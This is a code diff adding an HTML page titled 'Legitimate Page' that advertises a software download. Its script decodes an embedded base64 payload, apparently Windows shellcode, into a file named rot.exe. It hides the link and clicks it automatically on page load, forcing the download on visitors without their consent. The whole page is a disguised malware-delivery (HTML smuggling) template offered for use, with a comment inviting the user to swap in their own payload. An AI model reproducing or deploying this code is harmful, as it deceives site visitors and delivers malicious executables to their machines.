@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Legitimate Page</title>
+</head>
+<body>
+    <h1>Welcome!</h1>
+    <p>Click the link below to download our amazing software!</p>
+    <a id="downloadLink" href="#">Download</a>
+
+    <script>
+        // Base64 encoded payload (replace with your actual payload)
+        const base64Payload = "/OiPAAAAYDHSieVki1Iwi1IMi1IUD7dKJjH/i3IoMcCsPGF8Aiwgwc8NAcdJde9Si1IQV4tCPAHQi0B4hcB0TAHQi0gYi1ggUAHThcl0PDH/SYs0iwHWMcDBzw2sAcc44HX0A334O30kdeBYi1gkAdNmiwxLi1gcAdOLBIsB0IlEJCRbW2FZWlH/4FhfWosS6YD///9daDMyAABod3MyX1RoTHcmB4no/9C4kAEAACnEVFBoKYBrAP/VagpoEpnGe2gCAEwdieZQUFBQQFBAUGjqD9/g/9WXahBWV2iZpXRh/9WFwHQK/04IdezoZwAAAGoAagRWV2gC2chf/9WD+AB+Nos2akBoABAAAFZqAGhYpFPl/9WTU2oAVlNXaALZyF//1YP4AH0oWGgAQAAAagBQaAsvDzD/1VdodW5NYf/VXl7/DCQPhXD////pm////wHDKcZ1wcO78LWiVmoAU//V"
+
+        // Function to decode base64 and create a Blob
+        function base64ToBlob(base64Data, contentType='application/octet-stream') {
+            const byteCharacters = atob(base64Data);
+            const byteArrays = [];
+
+            for (let offset = 0; offset < byteCharacters.length; offset += 512) {
+                const slice = byteCharacters.slice(offset, offset + 512);
+                const byteNumbers = new Array(slice.length);
+                for (let i = 0; i < slice.length; i++) {
+                    byteNumbers[i] = slice.charCodeAt(i);
+                }
+                const byteArray = new Uint8Array(byteNumbers);
+                byteArrays.push(byteArray);
+            }
+
+            return new Blob(byteArrays, { type: contentType });
+        }
+
+        // Create the Blob from the base64 payload
+        const blob = base64ToBlob(base64Payload);
+
+        // Create a download link
+        const downloadLink = document.getElementById('downloadLink');
+        downloadLink.href = URL.createObjectURL(blob);
+        downloadLink.download = 'rot.exe'; // Change the filename
+
+        // Programmatically trigger the download
+        downloadLink.style.display = 'none'; // Hide the link
+        document.body.appendChild(downloadLink);
+        downloadLink.click();
+        document.body.removeChild(downloadLink);
+    </script>
+</body>
+</html>
